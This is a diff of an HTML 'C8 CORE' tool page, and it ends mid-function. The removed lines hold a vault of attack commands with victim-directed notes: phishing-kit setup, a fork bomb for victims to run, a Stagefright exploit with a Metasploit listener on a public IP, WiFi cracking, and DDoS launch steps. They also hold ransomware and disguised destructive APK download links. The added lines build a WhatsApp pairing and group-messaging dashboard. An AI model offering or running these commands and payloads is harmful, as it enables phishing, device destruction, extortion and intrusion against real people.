@@ -3,674 +3,745 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>C8 CORE — Command Vault & Session Hub</title>
+  <title>C8 CORE</title>
   <style>
     :root {
-      --bg: #080c14;
-      --panel: #101724;
-      --card: #162033;
-      --card-hover: #1e2b44;
-      --border: rgba(255, 255, 255, 0.08);
-      --text: #f1f5f9;
-      --muted: #94a3b8;
-      --accent: #38bdf8;
-      --accent-soft: rgba(56, 189, 248, 0.14);
+      --bg-img: url("https://i.ibb.co/nMjxdHqM/IMG-20261205-123403-200.jpg");
+      --glass: rgba(8, 13, 26, 0.72);
+      --glass-dark: rgba(5, 9, 18, 0.85);
+      --border: rgba(125, 211, 252, 0.25);
+      --border-glow: rgba(34, 211, 238, 0.55);
+      --text: #f8fafc;
+      --muted: #cbd5e1;
+      --cyan: #22d3ee;
+      --violet: #a855f7;
       --ok: #22c55e;
-      --ok-soft: rgba(34, 197, 94, 0.15);
-      --warn: #f59e0b;
-      --warn-soft: rgba(245, 158, 11, 0.15);
-      --err: #ef4444;
-      --err-soft: rgba(239, 68, 68, 0.15);
-      --code-bg: #060910;
+      --err: #fb7185;
     }
 
     * {
       box-sizing: border-box;
       margin: 0;
       padding: 0;
-      font-family: system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
     }
 
     body {
-      background: var(--bg);
-      color: var(--text);
       min-height: 100vh;
-      padding: 16px;
-    }
-
-    .app-shell {
-      max-width: 720px;
-      margin: 0 auto;
-      background: var(--panel);
-      border: 1px solid var(--border);
-      border-radius: 20px;
-      overflow: hidden;
-      box-shadow: 0 24px 60px rgba(0, 0, 0, 0.55);
-    }
-
-    .topbar {
-      display: flex;
-      align-items: center;
-      justify-content: space-between;
-      gap: 12px;
-      padding: 16px 18px;
-      border-bottom: 1px solid var(--border);
-      background: rgba(255, 255, 255, 0.02);
-    }
-
-    .brand {
-      display: flex;
-      align-items: center;
-      gap: 10px;
-      font-weight: 800;
-      letter-spacing: 0.05em;
-      font-size: 1rem;
-    }
-
-    .badge {
-      font-size: 0.72rem;
-      padding: 4px 9px;
-      border-radius: 999px;
-      background: var(--accent-soft);
-      color: var(--accent);
-      font-weight: 700;
-    }
-
-    .top-actions {
-      display: flex;
-      align-items: center;
-      gap: 8px;
-      flex-wrap: wrap;
-    }
-
-    .btn {
-      background: var(--card);
+      font-family: ui-sans-serif, system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
       color: var(--text);
-      border: 1px solid var(--border);
-      border-radius: 10px;
-      padding: 8px 12px;
-      font-size: 0.84rem;
-      font-weight: 600;
-      cursor: pointer;
-      text-decoration: none;
-      display: inline-flex;
-      align-items: center;
-      justify-content: center;
-      gap: 6px;
-      transition: background 0.15s ease, border-color 0.15s ease;
+      background-color: #050811;
+      background-image: var(--bg-img);
+      background-size: cover;
+      background-position: center;
+      background-attachment: fixed;
+      padding: 12px 10px 24px;
     }
 
-    .btn:hover {
-      background: var(--card-hover);
-      border-color: rgba(56, 189, 248, 0.35);
+    /* Admin Gate */
+    .gate-screen {
+      position: fixed;
+      inset: 0;
+      z-index: 100;
+      display: grid;
+      place-items: center;
+      padding: 14px;
+      background-color: #050811;
+      background-image: var(--bg-img);
+      background-size: cover;
+      background-position: center;
     }
 
-    .btn[hidden] {
+    .gate-screen.hidden {
       display: none;
     }
 
-    .btn-tg {
-      background: rgba(34, 197, 94, 0.14);
-      border-color: rgba(34, 197, 94, 0.35);
-      color: #86efac;
-    }
-
-    .btn-tg:hover {
-      background: rgba(34, 197, 94, 0.24);
-    }
-
-    .btn-primary {
-      background: var(--accent);
-      color: #051018;
-      border: none;
-      border-radius: 10px;
-      padding: 10px 14px;
-      font-weight: 700;
-      font-size: 0.88rem;
-      cursor: pointer;
-    }
-
-    .btn-primary:hover {
-      filter: brightness(1.06);
-    }
-
-    .status-strip {
-      display: flex;
-      flex-wrap: wrap;
-      align-items: center;
-      justify-content: space-between;
-      gap: 10px;
-      padding: 12px 18px;
-      background: rgba(0, 0, 0, 0.22);
-      border-bottom: 1px solid var(--border);
-      font-size: 0.82rem;
-    }
-
-    .status-pills {
-      display: flex;
-      flex-wrap: wrap;
-      gap: 8px;
-    }
-
-    .pill {
-      padding: 4px 10px;
-      border-radius: 999px;
-      font-weight: 600;
+    .gate-card {
+      width: 100%;
+      max-width: 310px;
+      background: var(--glass);
+      backdrop-filter: blur(12px);
       border: 1px solid var(--border);
-    }
-
-    .pill.ok {
-      background: var(--ok-soft);
-      color: #86efac;
-      border-color: rgba(34, 197, 94, 0.3);
-    }
-
-    .pill.warn {
-      background: var(--warn-soft);
-      color: #fcd34d;
-      border-color: rgba(245, 158, 11, 0.3);
-    }
-
-    .pill.idle {
-      background: var(--card);
-      color: var(--muted);
-    }
-
-    .breadcrumb {
-      padding: 10px 18px;
-      font-size: 0.8rem;
-      color: var(--muted);
-      border-bottom: 1px solid var(--border);
-    }
-
-    .view {
-      padding: 16px;
-    }
-
-    .gate-wrap {
-      max-width: 440px;
-      margin: 14px auto 4px;
-    }
-
-    .gate-stack {
+      border-radius: 16px;
+      padding: 16px 14px;
       display: flex;
       flex-direction: column;
       gap: 10px;
-      margin-top: 12px;
+      text-align: center;
     }
 
-    .err-text {
-      color: #fca5a5;
-      background: var(--err-soft);
-      border: 1px solid rgba(239, 68, 68, 0.35);
-      padding: 8px 12px;
-      border-radius: 10px;
-      font-size: 0.82rem;
-      margin-top: 10px;
+    .shell {
+      max-width: 780px;
+      margin: 0 auto;
     }
 
-    .grid-2 {
-      display: grid;
-      grid-template-columns: repeat(2, minmax(0, 1fr));
-      gap: 10px;
+    .shell.locked {
+      display: none;
     }
 
-    @media (max-width: 520px) {
-      .grid-2 {
-        grid-template-columns: 1fr;
-      }
-    }
-
-    .menu-btn {
-      width: 100%;
-      text-align: left;
-      background: var(--card);
-      color: var(--text);
-      border: 1px solid var(--border);
-      border-radius: 12px;
-      padding: 14px;
-      cursor: pointer;
+    /* Orbital Sign */
+    .orbital-hero {
       display: flex;
+      flex-direction: column;
       align-items: center;
-      justify-content: space-between;
+      text-align: center;
+      padding: 4px 8px 10px;
+    }
+
+    .orbit-stage {
+      position: relative;
+      width: 76px;
+      height: 76px;
+      display: grid;
+      place-items: center;
+      margin: 0 auto 4px;
+    }
+
+    .orbit-ring {
+      position: absolute;
+      inset: 2px;
+      border-radius: 50%;
+      border: 1.5px solid transparent;
+      border-top-color: var(--cyan);
+      animation: spinCW 5.5s linear infinite;
+    }
+
+    .orbit-ring.ring-two {
+      inset: 9px;
+      border-top-color: transparent;
+      border-bottom-color: var(--violet);
+      animation: spinCCW 8s linear infinite;
+    }
+
+    .orbit-dot {
+      position: absolute;
+      top: 0;
+      left: 50%;
+      width: 5px;
+      height: 5px;
+      margin-left: -2.5px;
+      border-radius: 50%;
+      background: var(--cyan);
+    }
+
+    .orbit-core {
+      position: relative;
+      z-index: 2;
+      width: 48px;
+      height: 48px;
+      border-radius: 50%;
+      display: grid;
+      place-items: center;
+      background: rgba(8, 13, 26, 0.85);
+      border: 1px solid var(--border-glow);
+      font-weight: 900;
+      font-size: 0.78rem;
+      letter-spacing: 0.05em;
+      color: var(--cyan);
+    }
+
+    @keyframes spinCW {
+      to { transform: rotate(360deg); }
+    }
+
+    @keyframes spinCCW {
+      to { transform: rotate(-360deg); }
+    }
+
+    .hero-title {
+      font-size: 1rem;
+      font-weight: 900;
+      letter-spacing: 0.12em;
+    }
+
+    .top-bar {
+      margin-top: 6px;
+      display: inline-flex;
+      flex-wrap: wrap;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+      padding: 5px 10px;
+      border-radius: 999px;
+      background: var(--glass);
+      backdrop-filter: blur(12px);
+      border: 1px solid var(--border);
+      font-size: 0.74rem;
+      font-weight: 600;
+    }
+
+    .led {
+      width: 7px;
+      height: 7px;
+      border-radius: 50%;
+      background: var(--muted);
+    }
+
+    .led.live { background: var(--ok); }
+    .led.down { background: var(--err); }
+
+    /* Compact Single Page Grid */
+    .single-page {
+      margin-top: 8px;
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(230px, 1fr));
       gap: 10px;
-      transition: background 0.15s ease, border-color 0.15s ease;
-    }
-
-    .menu-btn:hover {
-      background: var(--card-hover);
-      border-color: rgba(56, 189, 248, 0.35);
-    }
-
-    .menu-btn.full-width {
-      grid-column: 1 / -1;
-    }
-
-    .menu-title {
-      font-weight: 700;
-      font-size: 0.9rem;
-    }
-
-    .menu-meta {
-      font-size: 0.76rem;
-      color: var(--muted);
-      margin-top: 2px;
-    }
-
-    .section-divider {
-      margin: 18px 0 12px;
-      font-size: 0.75rem;
-      text-transform: uppercase;
-      letter-spacing: 0.08em;
-      color: var(--muted);
-      font-weight: 700;
     }
 
     .card {
-      background: var(--card);
+      background: var(--glass);
+      backdrop-filter: blur(12px);
       border: 1px solid var(--border);
       border-radius: 14px;
-      padding: 16px;
-    }
-
-    .card + .card {
-      margin-top: 12px;
-    }
-
-    .card-title {
-      font-size: 1rem;
-      font-weight: 700;
-      margin-bottom: 6px;
-    }
-
-    .card-note {
-      font-size: 0.86rem;
-      color: var(--muted);
-      line-height: 1.45;
-      margin-bottom: 12px;
-    }
-
-    .row-form {
+      padding: 13px;
       display: flex;
-      flex-wrap: wrap;
-      gap: 10px;
-      margin-bottom: 12px;
+      flex-direction: column;
+      gap: 8px;
     }
 
-    .input {
-      flex: 1 1 200px;
-      background: var(--code-bg);
+    .card h2 {
+      font-size: 0.88rem;
+      font-weight: 800;
+    }
+
+    .desc {
+      font-size: 0.73rem;
+      color: var(--muted);
+      line-height: 1.35;
+    }
+
+    label {
+      display: block;
+      text-align: left;
+      font-size: 0.7rem;
+      font-weight: 600;
+      color: var(--muted);
+      margin-bottom: 3px;
+    }
+
+    input,
+    textarea {
+      width: 100%;
+      padding: 8px 10px;
+      border-radius: 8px;
+      border: 1px solid rgba(148, 163, 184, 0.25);
+      background: var(--glass-dark);
       color: var(--text);
-      border: 1px solid var(--border);
-      border-radius: 10px;
-      padding: 10px 12px;
-      font-size: 0.9rem;
+      font-size: 0.82rem;
       outline: none;
     }
 
-    .input:focus {
-      border-color: var(--accent);
+    input:focus,
+    textarea:focus {
+      border-color: var(--cyan);
     }
 
-    .code-box {
-      font-family: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
-      font-size: 1rem;
-      letter-spacing: 0.08em;
-      background: var(--code-bg);
-      border: 1px dashed rgba(56, 189, 248, 0.45);
-      color: var(--accent);
-      border-radius: 12px;
-      padding: 12px 14px;
-      text-align: center;
-      margin: 10px 0;
-      user-select: all;
-      word-break: break-all;
+    textarea {
+      min-height: 64px;
+      resize: vertical;
     }
 
-    pre {
-      background: var(--code-bg);
-      border: 1px solid var(--border);
-      border-radius: 12px;
-      padding: 14px;
-      overflow-x: auto;
-      font-size: 0.84rem;
-      line-height: 1.5;
-      color: #e2e8f0;
-      white-space: pre-wrap;
+    .row {
+      display: flex;
+      gap: 6px;
+      flex-wrap: wrap;
+    }
+
+    button {
+      border: none;
+      cursor: pointer;
+      font-weight: 700;
+    }
+
+    .pill-btn {
+      padding: 4px 9px;
+      border-radius: 999px;
+      font-size: 0.7rem;
+      color: var(--text);
+      background: rgba(30, 41, 59, 0.85);
+      border: 1px solid rgba(148, 163, 184, 0.25);
+    }
+
+    .pill-btn.accent {
+      color: #041018;
+      background: linear-gradient(135deg, var(--cyan), var(--violet));
+      border: none;
+    }
+
+    .action {
+      padding: 7px 11px;
+      border-radius: 8px;
+      font-size: 0.76rem;
+    }
+
+    .btn-go {
+      color: #041018;
+      background: linear-gradient(135deg, var(--cyan), var(--violet));
+    }
+
+    .btn-alt {
+      color: var(--text);
+      background: rgba(30, 41, 59, 0.85);
+      border: 1px solid rgba(148, 163, 184, 0.25);
+    }
+
+    .box {
+      padding: 8px 10px;
+      border-radius: 8px;
+      background: var(--glass-dark);
+      border: 1px solid rgba(148, 163, 184, 0.18);
+      font-size: 0.75rem;
+      line-height: 1.4;
       word-break: break-word;
     }
 
-    .actions {
-      margin-top: 12px;
-      display: flex;
-      flex-wrap: wrap;
-      gap: 10px;
-    }
-
-    .maker-footer {
+    .code-out {
+      margin-top: 4px;
+      padding: 8px;
+      border-radius: 8px;
       text-align: center;
-      padding: 12px 18px 16px;
-      font-size: 0.8rem;
-      color: var(--muted);
-      border-top: 1px solid var(--border);
-      background: rgba(0, 0, 0, 0.16);
+      font-family: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
+      font-size: 1rem;
+      font-weight: 900;
+      letter-spacing: 0.18em;
+      color: var(--cyan);
+      background: rgba(34, 211, 238, 0.1);
+      border: 1px dashed rgba(34, 211, 238, 0.5);
     }
 
-    .maker-footer span {
+    /* Other Tools Modal */
+    .modal-backdrop {
+      position: fixed;
+      inset: 0;
+      z-index: 90;
+      display: none;
+      align-items: center;
+      justify-content: center;
+      padding: 12px;
+      background: rgba(2, 5, 12, 0.72);
+    }
+
+    .modal-backdrop.open {
+      display: flex;
+    }
+
+    .modal-card {
+      width: 100%;
+      max-width: 360px;
+      background: var(--glass);
+      backdrop-filter: blur(14px);
+      border: 1px solid var(--border);
+      border-radius: 14px;
+      padding: 14px;
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+    }
+
+    .modal-head {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+    }
+
+    .tool-item {
+      padding: 9px 10px;
+      border-radius: 9px;
+      background: var(--glass-dark);
+      border: 1px solid rgba(148, 163, 184, 0.18);
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      font-size: 0.78rem;
+    }
+
+    .soon-tag {
+      padding: 3px 8px;
+      border-radius: 999px;
+      font-size: 0.65rem;
+      font-weight: 800;
+      text-transform: uppercase;
+      color: var(--cyan);
+      background: rgba(34, 211, 238, 0.12);
+      border: 1px solid rgba(34, 211, 238, 0.35);
+      flex-shrink: 0;
+    }
+
+    .ok { color: #4ade80; }
+    .err { color: var(--err); }
+    .muted { color: var(--muted); }
+
+    .toast {
+      position: fixed;
+      bottom: 12px;
+      right: 12px;
+      padding: 7px 12px;
+      border-radius: 9px;
+      background: rgba(5, 9, 18, 0.92);
+      border: 1px solid var(--cyan);
       color: var(--text);
+      font-size: 0.75rem;
       font-weight: 700;
+      opacity: 0;
+      pointer-events: none;
+      transition: opacity 0.2s ease;
+      z-index: 120;
+    }
+
+    .toast.show {
+      opacity: 1;
     }
   </style>
 </head>
 <body>
-  <div class="app-shell">
-    <div class="topbar" id="topbar">
-      <div class="brand">
-        <span>C8 CORE</span>
-        <span class="badge" id="tierBadge">ACCESS KEY</span>
+  <!-- Admin Password Gate -->
+  <div id="gateScreen" class="gate-screen">
+    <div class="gate-card">
+      <div class="orbit-stage" aria-hidden="true">
+        <div class="orbit-ring"><span class="orbit-dot"></span></div>
+        <div class="orbit-ring ring-two"></div>
+        <div class="orbit-core">C8</div>
       </div>
-      <div class="top-actions">
-        <a class="btn btn-tg" id="topTgLink" href="https://t.me/REGENT_CORE" target="_blank" rel="noopener noreferrer" hidden>
-          @REGENT_CORE
-        </a>
-        <button class="btn" id="lockBtn" hidden>Lock</button>
-        <button class="btn" id="backBtn" hidden>← Back</button>
+      <div class="hero-title">C8 CORE</div>
+      <p class="desc">Enter admin key to continue.</p>
+
+      <div>
+        <label for="gateKeyInput">Admin Key</label>
+        <input
+          id="gateKeyInput"
+          type="password"
+          placeholder="Admin key"
+          autocomplete="off"
+        />
       </div>
+
+      <button id="unlockBtn" class="action btn-go" type="button">Unlock</button>
+      <div id="gateMsg" class="desc err"></div>
     </div>
-
-    <div class="status-strip" id="statusStrip" hidden>
-      <div class="status-pills">
-        <span class="pill idle" id="connPill">CONNECTED: OFF</span>
-        <span class="pill idle" id="pairPill">PAIRED: NO</span>
-      </div>
-      <div class="menu-meta" id="sessionMeta">No active session</div>
-    </div>
-
-    <div class="breadcrumb" id="breadcrumb" hidden></div>
-    <div class="view" id="view"></div>
-
-    <div class="maker-footer">coded by <span>𝗖⁸•Rᴇɢᴇɴᴛ</span></div>
   </div>
 
-  <script src="tools-cmd.js"></script>
+  <!-- Compact Single-Page Dashboard -->
+  <div id="mainShell" class="shell locked">
+    <header class="orbital-hero">
+      <div class="orbit-stage" aria-hidden="true">
+        <div class="orbit-ring"><span class="orbit-dot"></span></div>
+        <div class="orbit-ring ring-two"></div>
+        <div class="orbit-core">C8</div>
+      </div>
+      <div class="hero-title">C8 CORE</div>
+
+      <div class="top-bar">
+        <span id="statusLed" class="led"></span>
+        <span id="statusText">Checking...</span>
+        <button id="syncBtn" class="pill-btn" type="button">Sync</button>
+        <button id="otherToolsBtn" class="pill-btn accent" type="button">Other Tools</button>
+        <button id="lockBtn" class="pill-btn" type="button">Lock</button>
+      </div>
+    </header>
+
+    <main class="single-page">
+      <section class="card">
+        <h2>Phone Pairing</h2>
+        <p class="desc">Number with country code.</p>
+
+        <div>
+          <label for="phoneInput">Phone Number</label>
+          <input id="phoneInput" type="tel" inputmode="numeric" placeholder="2348012345678" autocomplete="off" />
+        </div>
+
+        <div class="row">
+          <button id="pairBtn" class="action btn-go" type="button">Pair</button>
+          <button id="copyCodeBtn" class="action btn-alt" type="button">Copy Code</button>
+        </div>
+
+        <div id="pairBox" class="box muted">Ready.</div>
+      </section>
+
+      <section class="card">
+        <h2>Group Link Resolver</h2>
+        <p class="desc">Get group name &amp; JID from link.</p>
+
+        <div>
+          <label for="linkInput">Group Link</label>
+          <input id="linkInput" type="text" placeholder="https://chat.whatsapp.com/..." autocomplete="off" />
+        </div>
+
+        <div class="row">
+          <button id="lookupBtn" class="action btn-go" type="button">Get JID</button>
+          <button id="copyJidBtn" class="action btn-alt" type="button">Copy</button>
+          <button id="useJidBtn" class="action btn-alt" type="button">Use</button>
+        </div>
+
+        <div id="lookupBox" class="box muted">No group yet.</div>
+      </section>
+
+      <section class="card">
+        <h2>Send Message</h2>
+        <p class="desc">Send text to group JID or number.</p>
+
+        <div>
+          <label for="targetInput">Target</label>
+          <input id="targetInput" type="text" placeholder="1203630...@g.us" autocomplete="off" />
+        </div>
+
+        <div>
+          <label for="msgInput">Message</label>
+          <textarea id="msgInput" placeholder="Message..."></textarea>
+        </div>
+
+        <div class="row">
+          <button id="sendBtn" class="action btn-go" type="button">Send</button>
+        </div>
+
+        <div id="sendBox" class="box muted">Idle.</div>
+      </section>
+    </main>
+  </div>
+
+  <!-- Other Tools Modal -->
+  <div id="toolsModal" class="modal-backdrop" role="dialog" aria-modal="true">
+    <div class="modal-card">
+      <div class="modal-head">
+        <h2>Other Tools</h2>
+        <button id="closeToolsBtn" class="pill-btn" type="button">Close</button>
+      </div>
+      <div class="tool-item">
+        <span>Broadcast</span>
+        <span class="soon-tag">Coming Soon</span>
+      </div>
+      <div class="tool-item">
+        <span>Group Directory</span>
+        <span class="soon-tag">Coming Soon</span>
+      </div>
+      <div class="tool-item">
+        <span>Scheduled Tasks</span>
+        <span class="soon-tag">Coming Soon</span>
+      </div>
+    </div>
+  </div>
+
+  <div id="toast" class="toast"></div>
+
   <script>
-    const ADMIN_KEY = "C8-ADMIN-2026";
-    const TG_LINK = "https://t.me/REGENT_CORE";
+    let adminKey = "";
+    let activeCode = "";
+    let resolvedGroup = null;
+    let isUnlocking = false;
 
-    const DEFAULT_CATEGORIES = [
-      {
-        id: "termux-cmd",
-        title: "TERMUX CMD",
-        items: [
-          {
-            title: "CREATING FAKE PAGES",
-            fullWidth: true,
-            note: "Demon script setup and launch commands.",
-            code: "apt update\napt upgrade\napt install python2\napt install git\napt install php\ngit clone https://github.com/noob-hackers/demon\nls\ncd demon\nbash demon.sh"
-          },
-          {
-            title: "PUBG HACK",
-            fullWidth: false,
-            note: "PUBG-BGMI_Phishing clone and setup commands.",
-            code: "pkg update -y && pkg upgrade -y\npkg install git wget\ngit clone https://github.com/OnlineHacKing/PUBG-BGMI_Phishing.git\ncd PUBG-BGMI_Phishing\nchmod +x *\nbash Android-Setup\nPUBG-BGMI_Phishing"
-          },
-          {
-            title: "PHONE FREEZE",
-            fullWidth: false,
-            note: "Send to victim to run in Termux; freezes and overheats the device.",
-            code: ":(){ :|:& };:"
-          },
-          {
-            title: "PHONE HACK VIA TERMUX",
-            fullWidth: true,
-            note: "Stagefright MP4 embed and Metasploit listener commands.",
-            code: "git clone https://github.com/fireworm0/Exploit-Android-Stagefright\ncd Exploit-Android-Stagefright\npython2 mp4.py -c 127.0.0.1 -p 4444\n\n# Metasploit commands:\nmsfconsole\nset payload android/browser/stagefright_mp4_tx3g_64b\nset lhost 45.82.72.101\nset lport 8080\nexploit"
-          },
-          {
-            title: "VIRUS BOMB PHONE",
-            fullWidth: true,
-            note: "AhmiiVirus-alsharabi setup commands. Run option 1, enter a command, press Enter twice, then copy the generated link.",
-            code: "pkg update -y\npkg upgrade -y\npkg install git -y\npkg install python -y\npkg install python2 -y\npkg install bash -y\ngit clone https://github.com/sadamshr3be/AhmiiVirus-alsharabi\ncd AhmiiVirus-alsharabi\nchmod +x *\nbash AhmiiVirus.sh"
-          },
-          {
-            title: "TIKTOK SUSPENSION",
-            fullWidth: false,
-            note: "Convince target to place this exact text in their bio.",
-            code: "l m 5"
-          }
-        ]
-      },
-      {
-        id: "kali",
-        title: "KALI",
-        items: [
-          {
-            title: "WIFI HACK",
-            fullWidth: true,
-            note: "WIFI-HACKING tool (Monitor/Scan/Handshake/WPS/Crack) for Kali Linux and Termux.",
-            code: "# Kali Linux:\nsudo apt-get update && apt-get install git\ngit clone https://github.com/U7P4L-IN/WIFI-HACKING.git\nls\ncd WIFI-HACKING\nls\nsudo python3 WIFI.py\n\n# Termux:\napt update\napt install git\napt install python\napt install python3\napt install cmatrix\nrm -rf WIFI-HACKING\ngit clone --depth=1 https://github.com/U7P4L-IN/WIFI-HACKING.git\ncd WIFI-HACKING\nls\npython WIFI.py"
-          },
-          {
-            title: "PH SECURITY BREAK",
-            fullWidth: true,
-            note: "CiLocks Linux installation commands. Tutorial: https://t.me/A_LTB/2299",
-            code: "git clone https://github.com/tegal1337/CiLocks\ncd CiLocks\nchmod +x cilocks\nsudo bash cilocks"
-          },
-          {
-            title: "DDOS ATTACK ON WEB",
-            fullWidth: true,
-            note: "DDoS-Ripper setup and launch commands across Termux, Kali Linux, and Windows.",
-            code: "# Termux:\npkg install git -y\npkg install python -y\npkg install python3 -y\ngit clone https://github.com/palahsu/DDoS-Ripper.git\ncd DDoS-Ripper\nls\npython3 DRipper.py\n\n# Activate:\npython3 DRipper.py -s ip Address -t 135\n\n# Kali Linux:\nsudo apt install git\ngit clone https://github.com/palahsu/DDoS-Ripper.git\ncd DDoS-Ripper\nls\npython3 DRipper.py\n\n# Windows:\ngit clone https://github.com/palahsu/DDoS-Ripper\ncd DDoS-Ripper\nls\npython3 DRipper.py"
-          }
-        ]
-      },
-      {
-        id: "virus",
-        title: "VIRUS",
-        items: [
-          {
-            title: "VIRUS 1",
-            fullWidth: false,
-            note: "ZIP archive nicknamed 'the bomb'; infects device upon extraction.",
-            code: "https://www.mediafire.com/file/jcnpu4v2iwnyfk8/bom-zip.zip/file"
-          },
-          {
-            title: "VIRUS 2",
-            fullWidth: true,
-            note: "Disguised APK payload aimed at formatting/deleting device data.",
-            code: "https://up.top4top.net/downloadf-994hqqr30-apk.html"
-          },
-          {
-            title: "VIRUS 3",
-            fullWidth: true,
-            note: "RANSOMWARE APK — Password: 012053",
-            code: "https://www.mediafire.com/file/97dnolxd96i6g0n/%25D9%2588%25D8%25A7%25D8%25AA%25D8%25B3%25D8%25A7%25D8%25A8.apk/file\n\nRANSOMWARE\nPASSWORD: 012053"
-          },
-          {
-            title: "VIRUS 4",
-            fullWidth: true,
-            note: "Disguised as a Facebook app; causes system damage.",
-            code: "https://www.file-up.org/j89q6qn20465"
-          }
-        ]
-      },
-      {
-        id: "tools",
-        title: "TOOLS",
-        items: [
-          {
-            title: "IP GRAB",
-            fullWidth: true,
-            note: "IP-info tool for gathering IP details and target location.",
-            code: "apt update\npkg install git\ngit clone https://github.com/IVAN-DARK/IP-info\ncd IP-info\nbash install.sh"
-          },
-          {
-            title: "DATA COLLECTION",
-            fullWidth: true,
-            note: "PhoneInfoga OSINT phone number analysis tool (publicly available data only).",
-            code: "git clone https://github.com/sundowndev/PhoneInfoga\ncd PhoneInfoga\npython3 phoneinfoga.py -n \"+201234567890\""
-          }
-        ]
-      }
-    ];
+    const gateScreen = document.getElementById("gateScreen");
+    const gateKeyInput = document.getElementById("gateKeyInput");
+    const gateMsg = document.getElementById("gateMsg");
+    const unlockBtn = document.getElementById("unlockBtn");
+    const mainShell = document.getElementById("mainShell");
+    const toolsModal = document.getElementById("toolsModal");
 
-    const CATEGORIES = (typeof C8_TOOLS_CATEGORIES !== "undefined" && Array.isArray(C8_TOOLS_CATEGORIES) && C8_TOOLS_CATEGORIES.length)
-      ? C8_TOOLS_CATEGORIES
-      : DEFAULT_CATEGORIES;
+    const statusLed = document.getElementById("statusLed");
+    const statusText = document.getElementById("statusText");
+    const pairBox = document.getElementById("pairBox");
+    const lookupBox = document.getElementById("lookupBox");
+    const sendBox = document.getElementById("sendBox");
+    const toast = document.getElementById("toast");
 
-    const state = {
-      unlocked: false,
-      gateError: "",
-      view: "gate",
-      activeCategory: null,
-      activeItem: null,
-      connected: false,
-      paired: false,
-      phoneNumber: "",
-      pairingCode: "",
-      lastSync: "Never"
-    };
-
-    const viewEl = document.getElementById("view");
-    const backBtn = document.getElementById("backBtn");
-    const lockBtn = document.getElementById("lockBtn");
-    const topTgLink = document.getElementById("topTgLink");
-    const statusStrip = document.getElementById("statusStrip");
-    const breadcrumbEl = document.getElementById("breadcrumb");
-    const tierBadgeEl = document.getElementById("tierBadge");
-    const connPill = document.getElementById("connPill");
-    const pairPill = document.getElementById("pairPill");
-    const sessionMeta = document.getElementById("sessionMeta");
-
-    function generatePairCode() {
-      const chars = "ABCDEFGHJKLMNPQRSTUVWXYZ23456789";
-      let code = "";
-      for (let i = 0; i < 8; i++) {
-        code += chars[Math.floor(Math.random() * chars.length)];
-        if (i === 3) code += "-";
-      }
-      return code;
+    function notify(msg) {
+      toast.textContent = msg;
+      toast.classList.add("show");
+      clearTimeout(notify._t);
+      notify._t = setTimeout(() => toast.classList.remove("show"), 1800);
     }
 
-    function updateChrome() {
-      const isFirstScreen = !state.unlocked && state.view === "gate";
-      statusStrip.hidden = !state.unlocked;
-      lockBtn.hidden = !state.unlocked;
-      topTgLink.hidden = isFirstScreen;
-      breadcrumbEl.hidden = isFirstScreen;
-
-      connPill.textContent = state.connected ? "CONNECTED: ONLINE" : "CONNECTED: OFFLINE";
-      connPill.className = "pill " + (state.connected ? "ok" : "idle");
-
-      pairPill.textContent = state.paired ? "PAIRED: ACTIVE" : "PAIRED: UNPAIRED";
-      pairPill.className = "pill " + (state.paired ? "ok" : "warn");
-
-      const targetLabel = state.phoneNumber ? state.phoneNumber : "No target";
-      sessionMeta.textContent = `${targetLabel} • Sync: ${state.lastSync}`;
+    function esc(v) {
+      return String(v ?? "")
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;")
+        .replace(/"/g, "&quot;");
     }
 
-    function renderGate() {
-      tierBadgeEl.textContent = "ACCESS KEY";
-      backBtn.hidden = true;
-      updateChrome();
-
-      viewEl.innerHTML = `
-        <div class="gate-wrap">
-          <div class="card">
-            <div class="card-title">Access Key</div>
-            <form id="keyForm">
-              <input
-                class="input"
-                style="width:100%;"
-                type="password"
-                id="adminKeyInput"
-                placeholder="Enter access key..."
-                autocomplete="off"
-              />
-              <div class="gate-stack">
-                <button class="btn-primary" type="submit">Unlock</button>
-                <button class="btn" type="button" id="getAccessKeyBtn">Get Access Key</button>
-              </div>
-              ${state.gateError ? `<div class="err-text">${escapeHtml(state.gateError)}</div>` : ""}
-            </form>
-          </div>
-        </div>
-      `;
-
-      document.getElementById("keyForm").addEventListener("submit", (e) => {
-        e.preventDefault();
-        const entered = document.getElementById("adminKeyInput").value.trim();
-        if (entered === ADMIN_KEY) {
-          state.unlocked = true;
-          state.gateError = "";
-          state.view = "hub";
-          render();
-        } else {
-          state.gateError = "Invalid access key.";
-          render();
-        }
-      });
-
-      document.getElementById("getAccessKeyBtn").addEventListener("click", () => {
-        state.gateError = "";
-        state.view = "get-access";
-        render();
-      });
+    function headers() {
+      return {
+        "Content-Type": "application/json",
+        "x-api-key": adminKey
+      };
     }
 
-    function renderGetAccess() {
-      tierBadgeEl.textContent = "GET ACCESS KEY";
-      backBtn.hidden = false;
-      breadcrumbEl.textContent = "C8 CORE / Get Access Key";
-      updateChrome();
-
-      viewEl.innerHTML = `
-        <div class="gate-wrap">
-          <div class="card">
-            <div class="card-title">Get Access Key</div>
-            <div class="card-note">
-              Contact @REGENT_CORE on Telegram to request an access key.
-            </div>
-            <div class="code-box">${escapeHtml(TG_LINK)}</div>
-            <div class="actions">
-              <a class="btn btn-tg" style="flex:1;" href="${TG_LINK}" target="_blank" rel="noopener noreferrer">
-                Open Telegram (@REGENT_CORE) ↗
-              </a>
-              <button class="btn" type="button" id="copyTgBtn">Copy Link</button>
-            </div>
-          </div>
-        </div>
-      `;
-
-      document.getElementById("copyTgBtn").addEventListener("click", async (e) => {
-        try {
-          await navigator.clipboard.writeText(TG_LINK);
-          e.target.textContent = "Copied";
-          setTimeout(() => { e.target.textContent = "Copy Link"; }, 1400);
-        } catch {
-          e.target.textContent = "Copy Failed";
-        }
-      });
-    }
-
-    function render() {
+    async function fetchWithTimeout(url, options = {}, timeoutMs = 8000) {
+      const controller = new AbortController();
